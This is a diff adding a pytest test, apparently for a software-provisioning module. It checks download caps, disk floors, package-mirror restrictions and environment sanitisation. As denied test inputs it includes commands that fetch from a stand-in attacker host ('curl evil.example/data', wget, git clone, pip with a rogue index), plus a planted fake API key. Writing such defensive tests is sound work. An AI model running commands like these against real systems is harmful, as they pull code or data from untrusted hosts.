@@ -1189,3 +1189,211 @@ def test_h2_h3_default_hooks_assets_selection_env_mirrors_secrets(
             probe_fn=hooks["probe_fn"], requirements={"steps": 2},
             fetcher=fake_fetch, free_bytes=50 * GIB)
     assert eiu.value.code == "PROVISIONING_SELECTION_UNVERIFIABLE"
+
+
+def test_phase3_review_budget_stack_probe_env_apt_mirror_and_bare_hosts(
+        tmp_path, monkeypatch):
+    from types import SimpleNamespace
+    payload = b"Z" * 60 if False else b"Z" * 60
+    payload = b"Z" * 60
+    sha = hashlib.sha256(payload).hexdigest()
+    # 1) run_install_and_probe 超单批 cap / 低于磁盘底线 → 不调 fetcher/install/probe
+    env_cap = PR.ProvisioningEnvelope(tmp_path / "cap",
+                                      allowed_sources=["hf-mirror"],
+                                      max_batch_download_bytes=50)
+    recipe_60 = {"assets": [{
+        "name": "a", "source": "https://hf-mirror.com/a",
+        "url": "https://hf-mirror.com/a", "version": "1", "sha256": sha,
+        "license": "mit", "bytes": 60}],
+        "minimal_step": {"steps": 1}}
+    side: list[str] = []
+    with pytest.raises(ProductError) as eic:
+        PR.run_install_and_probe(
+            env_cap, recipe_60,
+            install_fn=lambda _i: side.append("install"),
+            probe_fn=lambda _i: side.append("probe"),
+            fetcher=lambda *a: side.append("fetch"), free_bytes=50 * GIB)
+    assert eic.value.code == "PROVISIONING_BATCH_CAP_EXCEEDED" and side == []
+    env_floor = PR.ProvisioningEnvelope(tmp_path / "floor",
+                                        allowed_sources=["hf-mirror"],
+                                        max_batch_download_bytes=1000)
+    with pytest.raises(ProductError) as eif:
+        PR.run_install_and_probe(
+            env_floor, recipe_60,
+            install_fn=lambda _i: side.append("install"),
+            probe_fn=lambda _i: side.append("probe"),
+            fetcher=lambda *a: side.append("fetch"),
+            free_bytes=env_floor.min_free_bytes + 10)
+    assert eif.value.code == "PROVISIONING_DISK_FLOOR" and side == []
+    # 2) contract build 超单批 cap → 阻塞
+    cfg_cap = _cfg(tmp_path / "ccap",
+                   provisioning={"allowed_sources": ["hf-mirror"],
+                                 "max_batch_download_bytes": 50},
+                   assets=[{"name": "a", "url": "https://hf-mirror.com/a",
+                            "bytes": 60, "license": "mit", "sha256": sha,
+                            "version": "1"}])
+    bad_c = CF.build_contract(_task(cfg_cap), cfg_cap)
+    assert bad_c["status"] == "needs_clarification"
+    assert any("PROVISIONING_BATCH_CAP_EXCEEDED" in x
+               for x in bad_c["clarifications"])
+    # 3) install_selected_stack 超 cap → 在 install/probe/fetch 前拒绝
+    env_sel_cap = PR.ProvisioningEnvelope(
+        tmp_path / "selcap",
+        allowed_sources=["https://github.com/allowed-org"],
+        max_batch_download_bytes=50)
+    sel = {"name": "s", "source": "https://github.com/allowed-org/repo",
+           "commit": "d" * 40, "version": "v1", "license": "mit",
+           "reason": "最贴合",
+           "artifact_url": "https://github.com/allowed-org/repo/a.tgz",
+           "bytes": 60, "sha256": sha, "dest_rel": "s.tgz"}
+    rec = PR.validate_stack_selection(env_sel_cap, sel)
+    with pytest.raises(ProductError) as eis:
+        PR.install_selected_stack(
+            env_sel_cap, rec,
+            install_fn=lambda _i: side.append("install"),
+            probe_fn=lambda _i: side.append("probe"),
+            fetcher=lambda *a: side.append("fetch"), free_bytes=50 * GIB)
+    assert eis.value.code == "PROVISIONING_BATCH_CAP_EXCEEDED" and side == []
+    # 4) 默认 hooks：recipe env 在 probe 可见；stack_probe.assets 被 fetch+校验；
+    #    pip/apt 配置只指向清华；recipe env 的 PIP_FIND_LINKS 被拒；裸 host 拒绝
+    monkeypatch.setenv("ANTHROPIC_API_KEY", "sk-" + "SECRETLEAK1234567890")
+    env_d = PR.ProvisioningEnvelope(
+        tmp_path / "dflt",
+        allowed_sources=["hf-mirror", "https://github.com/allowed-org"])
+    hooks = PR.default_provisioning_hooks()
+    fetched: list[str] = []
+    sub_calls: list[dict] = []
+
+    def fake_fetch(item, dest):
+        fetched.append(item["name"])
+        dest.parent.mkdir(parents=True, exist_ok=True)
+        dest.write_bytes(payload)
+        return len(payload)
+
+    def fake_run(argv, **kw):
+        sub_calls.append({"argv": list(argv), "env": dict(kw.get("env") or {})})
+        if "--probe" in " ".join(argv):
+            return SimpleNamespace(
+                returncode=0,
+                stdout='{"import_ok": true, "minimal_step_ok": true, '
+                       '"steps_run": 2, "egl_headless": true, '
+                       '"sensor_probe_ok": true}\n', stderr="")
+        return SimpleNamespace(returncode=0, stdout="ok\n", stderr="")
+
+    monkeypatch.setattr(PR, "_default_fetch", fake_fetch)
+    monkeypatch.setattr(PR.subprocess, "run", fake_run)
+    recipe = {
+        "assets": [{"name": "pkg", "source": "https://hf-mirror.com/pkg",
+                    "url": "https://hf-mirror.com/pkg", "version": "1",
+                    "sha256": sha, "license": "mit", "bytes": len(payload),
+                    "dest_rel": "pkg.bin"}],
+        "env": {"PYTHONPATH": "/opt/custom-python"},
+        "install_commands": ["pip install --index-url $PIP_INDEX_URL x"],
+        "probe_commands": ["python probe.py --probe"],
+        "minimal_step": {"steps": 2, "sensor": True, "headless_egl": True},
+    }
+    out = PR.run_install_and_probe(
+        env_d, recipe, install_fn=hooks["install_fn"],
+        probe_fn=hooks["probe_fn"], fetcher=fake_fetch, free_bytes=50 * GIB)
+    assert out["status"] == "installed_and_probed"
+    assert fetched == ["pkg"]
+    assert len(sub_calls) == 2
+    e_inst, e_probe = sub_calls[0]["env"], sub_calls[1]["env"]
+    # 默认探针与安装共享同一 sanitized recipe env 与资产路径
+    assert e_probe["PYTHONPATH"] == "/opt/custom-python"
+    assert e_probe["PROVISIONING_ASSET_PKG"].endswith("pkg.bin")
+    assert e_inst["PROVISIONING_ASSET_PKG"].endswith("pkg.bin")
+    # pip/apt 受控配置文件只指向授权清华镜像
+    pip_conf = Path(e_inst["PIP_CONFIG_FILE"])
+    apt_conf = Path(e_inst["APT_CONFIG"])
+    assert pip_conf.is_file() and any(
+        h in pip_conf.read_text(encoding="utf-8")
+        for h in PR.PACKAGE_MIRROR_HOSTS)
+    assert apt_conf.is_file()
+    sources = (apt_conf.parent / "apt.sources.list").read_text(encoding="utf-8")
+    assert "pypi.tuna.tsinghua.edu.cn" in sources or \
+        "mirrors.tuna.tsinghua.edu.cn" in sources or \
+        "mirrors.ustc.edu.cn" in sources
+    assert "PIP_FIND_LINKS" not in e_inst and "PIP_TRUSTED_HOST" not in e_inst
+    # recipe env 注入 PIP_FIND_LINKS/PIP_CONFIG_FILE → 执行前拒绝
+    for bad_env in ({"PIP_FIND_LINKS": "https://evil.example/simple"},
+                    {"PIP_CONFIG_FILE": "/tmp/evil.conf"}):
+        before = len(sub_calls)
+        with pytest.raises(ProductError) as eienv:
+            PR.run_install_and_probe(
+                env_d, dict(recipe, env=bad_env),
+                install_fn=hooks["install_fn"], probe_fn=hooks["probe_fn"],
+                fetcher=fake_fetch, free_bytes=50 * GIB)
+        assert eienv.value.code == "PROVISIONING_ENV_FORBIDDEN"
+        assert len(sub_calls) == before
+    # 裸 host / 无 scheme / 包参数外源：命令执行前拒绝
+    for bad_cmd, code in [
+            ("curl evil.example/data", "PROVISIONING_SOURCE_DENIED"),
+            ("wget evil.example/x", "PROVISIONING_SOURCE_DENIED"),
+            ("git clone git@evil.example:repo/x", "PROVISIONING_SOURCE_DENIED"),
+            ("pip install -i https://evil.example/simple x",
+             "PROVISIONING_MIRROR_DENIED"),
+            ("pip install --find-links https://mirrors.aliyun.com/simple x",
+             "PROVISIONING_MIRROR_DENIED"),
+            ("apt-get install -o x=http://mirrors.aliyun.com/ubuntu x",
+             "PROVISIONING_MIRROR_DENIED")]:
+        with pytest.raises(ProductError) as eicmd:
+            PR._validate_command_urls([bad_cmd], env_d)
+        assert eicmd.value.code == code, (bad_cmd, eicmd.value.code)
+    # stack_probe.assets：经 contract 绑定并传入安装/探针（fetch+sha 校验+env）
+    env_sp = PR.ProvisioningEnvelope(
+        tmp_path / "stackprobe",
+        allowed_sources=["https://github.com/allowed-org"])
+    extra_payload = b"E" * 30
+    extra_sha = hashlib.sha256(extra_payload).hexdigest()
+
+    def fake_fetch2(item, dest):
+        fetched.append(item["name"])
+        dest.parent.mkdir(parents=True, exist_ok=True)
+        dest.write_bytes(payload if item["name"] == "s" else extra_payload)
+        return len(dest.read_bytes())
+
+    fetched.clear()
+    sub_calls.clear()
+    rec = PR.validate_stack_selection(env_sp, sel)
+    req = {"steps": 2, "sensor": True, "headless_egl": True,
+           "assets": [{"name": "extra",
+                       "source": "https://github.com/allowed-org/extra.tgz",
+                       "url": "https://github.com/allowed-org/extra.tgz",
+                       "bytes": 30, "sha256": extra_sha, "license": "mit",
+                       "version": "1", "dest_rel": "extra.tgz"}],
+           "install_commands": ["echo $PROVISIONING_SELECTION_COMMIT"],
+           "probe_commands": ["python probe.py --probe"]}
+    out2 = PR.install_selected_stack(
+        env_sp, rec, install_fn=hooks["install_fn"], probe_fn=hooks["probe_fn"],
+        requirements=req, fetcher=fake_fetch2, free_bytes=50 * GIB)
+    assert out2["status"] == "stack_installed_and_probed"
+    assert fetched == ["s", "extra"]
+    assert len(sub_calls) == 2
+    pe = sub_calls[1]["env"]
+    assert pe["PROVISIONING_SELECTION_ASSET"].endswith("s.tgz")
+    assert pe["PROVISIONING_ASSET_EXTRA"].endswith("extra.tgz")
+    assert pe["PROVISIONING_SELECTION_COMMIT"] == "d" * 40
+    # _default_image_inspect 也走 sanitize env，假造 secret 不进 docker 子进程
+    inspect_envs: list[dict] = []
+
+    def fake_inspect_run(argv, **kw):
+        inspect_envs.append(dict(kw.get("env") or {}))
+        return SimpleNamespace(returncode=0, stdout="sha256:abc\n", stderr="")
+
+    monkeypatch.setattr(PR.subprocess, "run", fake_inspect_run)
+    assert PR._default_image_inspect("img:1") == "sha256:abc"
+    assert inspect_envs and "ANTHROPIC_API_KEY" not in inspect_envs[0]
+    assert inspect_envs[0]["SIMPRAXIS_USE_PROXY"] == "0"
+    # 默认适配器预算超 cap：任何 fetch 前拒绝
+    env_small = PR.ProvisioningEnvelope(
+        tmp_path / "small", allowed_sources=["hf-mirror"],
+        max_batch_download_bytes=10)
+    fetched.clear()
+    with pytest.raises(ProductError) as eid2:
+        PR.run_install_and_probe(
+            env_small, recipe, install_fn=hooks["install_fn"],
+            probe_fn=hooks["probe_fn"], fetcher=fake_fetch,
+            free_bytes=50 * GIB)
+    assert eid2.value.code == "PROVISIONING_BATCH_CAP_EXCEEDED"
+    assert fetched == []
